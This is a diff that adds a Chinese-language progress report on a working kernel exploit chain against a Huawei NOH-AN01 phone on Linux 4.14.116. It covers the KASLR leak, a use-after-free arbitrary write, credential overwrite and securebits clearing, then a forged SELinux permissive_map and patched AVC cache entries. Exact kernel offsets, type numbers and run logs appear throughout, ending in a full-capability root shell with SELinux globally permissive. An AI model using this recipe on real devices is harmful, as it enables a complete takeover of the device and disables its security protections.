@@ -1,0 +1,82 @@
+阶段 6 v14：SELinux 全局 permissive + 可用 uid=0 子进程（root shell）真机成功（2026-12-27 05:57）
+================================================================================
+设备：NOH-AN01（Kirin 9000，Linux 4.14.116）
+boot_id：83e5d5e6-8b78-4f17-b63a-9507e36cffb9
+slide：由 stage5 内嵌 tracefs 泄漏自动求得（本次 image_text 见日志）
+程序：NOH-AN01-Kit/probe/stage5（v14，源码 stage5.c）
+
+一、成功路径（一次运行内完成）
+1) 阶段 1–5 与之前相同：tracefs 泄漏 KASLR → KernelSnitch 泄漏 mm_struct → 页回收 → 悬空 waiter →
+   pselect 栈伪造 → sched_setattr 触发 rb_erase 任意写 → 劫持 ashmem_misc.fops → configfs kRead/kWrite。
+2) v10：pid=0 + 原地改 cred（uid/gid/euid…=0，cap 全满）→ setresuid(0,0,0) 成功（commit_creds）。
+3) v14-a：把新 cred 的 securebits（cred+0x24）清零。
+   - 发现：shell 原始 cred 的 securebits=0x2f（含 SECURE_NOROOT bit0），
+     导致 execve 时 cap_bprm_set_creds 跳过 root 能力提升，exec 后 CapEff=0（子 shell 无法写目录）。
+   - 清零后 exec /system/bin/sh 得到 CapEff=0000007fffffffff。
+4) v11：SELinux policydb.permissive_map 热换（与 CDY-GhostLock-KernelSU 4.14.116 方案同源）
+   - 反汇编核对 NOH 4.14.116：
+       policydb @ 相对 _text 0x03105d80
+       permissive_map.node   @ policydb+0x1c0
+       permissive_map.highbit@ policydb+0x1c8
+       ebitmap_node: next@0, maps[6]@8..0x37, startbit@0x38；EBITMAP_SIZE=0x180(384)
+       security_compute_av.cfi 0x735c0c 内联查 permissive_map（scontext type 命中→ avd.flags|=1）
+       avc_denied 0x718964：若 avd.flags bit0(AVD_FLAGS_PERMISSIVE) 则放行返回 0。
+     NOH 类型号实测（sidtab 解码）：shell=1153、init=766、kernel=779、system_server=1165、
+       zygote=1218、untrusted_app=1182、adbd=238（全策略 type 最大 2671）。
+   - 在 payload 页 0x5000 写入 8 个 fake ebitmap_node（startbit=0,384,...,2688，maps 全 0xff，
+     next 链），覆盖 type 0..3071；kw 写 policydb.permissive_map.node → fake nodes，
+     highbit → 3136，回读确认 PERM_ARMED（写入未被 HISI_SELINUX_PROT 丢弃）。
+5) v14-b（关键补齐）：遍历并给**已缓存的 AVC 节点**打 AVD_FLAGS_PERMISSIVE 位。
+   - 发现：permissive_map 只影响 security_compute_av（AVC cache miss）；已缓存的拒绝条目不会自动放行
+     （例如 shell→shell 的 capability 类缓存条目早已存在 → setgroups/chmod 仍 EPERM）。
+   - 反汇编 avc_lookup 0x718044：avc_cache.slots[512] @ g_text+0x030fd0b8；
+     avc_node: ssid@0 tsid@4 tclass@8 avd.allowed@0xc flags@0x1c，list.next@0x28（slot 存 &node+0x28）。
+   - v14 实测：kread 512 slots → 267 条链、507 个节点，全部 flags|=1（patched=507 bad=0）。
+6) 验证（同一进程内，permissive 后）：
+   - setgroups(0,NULL) ret=0（capability 检查通过）
+   - chmod("/data/local/tmp",0777) ret=0（CAP_FOWNER 通过）
+   - open/read /sys/fs/selinux/policy 成功 magic=8cff7cf9 08000000
+   - open/read /proc/sys/kernel/modprobe 成功 '/sbin/modprobe'
+   - open /proc/sys/kernel/core_pattern O_WRONLY 成功
+   - open/read /proc/kallsyms 成功
+   - 外部普通 shell（uid=2000）同样可读 modprobe/core_pattern/selinux policy → 全局 permissive 生效
+7) v12：fork + exec 子进程测试（copy_process → hkip_init_task 按 cred root 形态通过 hvc 给子 pid 登记位图）
+   - child pid=10910 uid=0 euid=0 gid=0 egid=0，attr=u:r:shell:s0
+   - execve("/system/bin/sh","-c","id; ...") 成功：
+       uid=0(root) gid=0(root) groups=0(root) context=u:r:shell:s0
+       Uid 0 0 0 0 / Gid 0 0 0 0
+       CapInh 0 / CapPrm 0000007fffffffff / CapEff 0000007fffffffff / CapBnd 0000007fffffffff
+   - 子 shell 成功写 /data/local/tmp/root_child_sh.txt（完整权限 root shell 可用）
+8) 主进程保持存活（pid=0；持 payload 页 + hfd），避免 exit 导致 permissive_map 悬空。
+
+二、关键 v14 日志节选（完整见 阶段6_v14_完整root_20261227_0557.log）
+[    17.211] [*] v13: task+0x7b0 read=4 value=0(0x0)
+[    17.211] [*] v13: cred inh=0000000000000000 perm=0000007fffffffff eff=0000007fffffffff bset=0000007fffffffff amb=0000000000000000 sec=ffffffc3efc8ff40 userns=ffffff93afbbb050
+[    17.212] [*] v13: [pre-perm] setgroups(0,NULL) ret=-1 errno=1
+[    17.212] [*] v13: [pre-perm] chmod ret=-1 errno=1
+[    17.212] [*] v11: after setresuid cred=ffffffc30bf423c0 (read=8) uid=0
+[    17.212] [*] v14: clear securebits(cred+0x24): write=4 readback=0x0 rd=4
+[    17.213] [*] v11: policydb.permissive_map before node=0000000000000000 highbit=0 protect=1
+[    17.213] [*] v11: fake ebitmap nodes @ffffffc308d74180 write=512 errno=0 (types 0..3071)
+[    17.213] [*] v11: write node=8(e0) hi=4(e0) -> readback node=ffffffc308d74180(8/e0) hi=3136(4/e0) PERM_ARMED
+[    17.273] [*] v14: avc flags patch: kread=4096 chains=267 nodes=507 patched=507 bad=0
+[    17.291] [*] v11: uid=0 euid=0 gid=0 egid=0
+[    17.292] [*] v13: [post-perm] setgroups(0,NULL) ret=0 errno=0
+[    17.292] [*] v13: [post-perm] chmod ret=0 errno=0
+[    17.293] [*] v12: chmod(/data/local/tmp,0777)=0 errno=0
+[    17.364] [*] v12 fork child=10910 wait=10910 status=0 exited=1 exitcode=0 sig=0
+[    17.365] [+] v11: done; keeping process alive (pid=0, payload page + hfd held)
+
+三、证据文件
+- 阶段6_v14_完整root_20261227_0557.log      （stage34.log 完整日志）
+- 阶段6_v14_root_child_out_20261227_0557.txt（fork 后 exec 前置子进程输出）
+- 阶段6_v14_root_child_sh_20261227_0557.txt （exec /system/bin/sh 后的 id/caps/attr 输出）
+
+四、已知风险/注意
+- 触发阶段 sched_setattr 前有 pselect 栈覆盖空档竞态（约 2/3 命中；失败会 panic 重启 ~40-60 秒恢复），
+  重启后直接重跑即可（每 boot 必须重跑，slide/线性映射地址随机）。
+- 同一 boot 内可以再跑（成功了也可；但建议一次成功就保持进程存活，不要再触发）。
+- 进程退出/被 timeout 杀掉会让 policydb.permissive_map 指向已释放的 payload 页 → 可能崩溃；
+  v14 成功后会无限 sleep 保活，正式使用时不要 kill。
+- HKIP：主线程 pid=0；它 fork 出的子进程由 copy_process→hkip_init_task 通过 hvc 自动登记 root 位图，
+  因此子进程/子 shell（pid≠0）可用、可再 fork/exec。
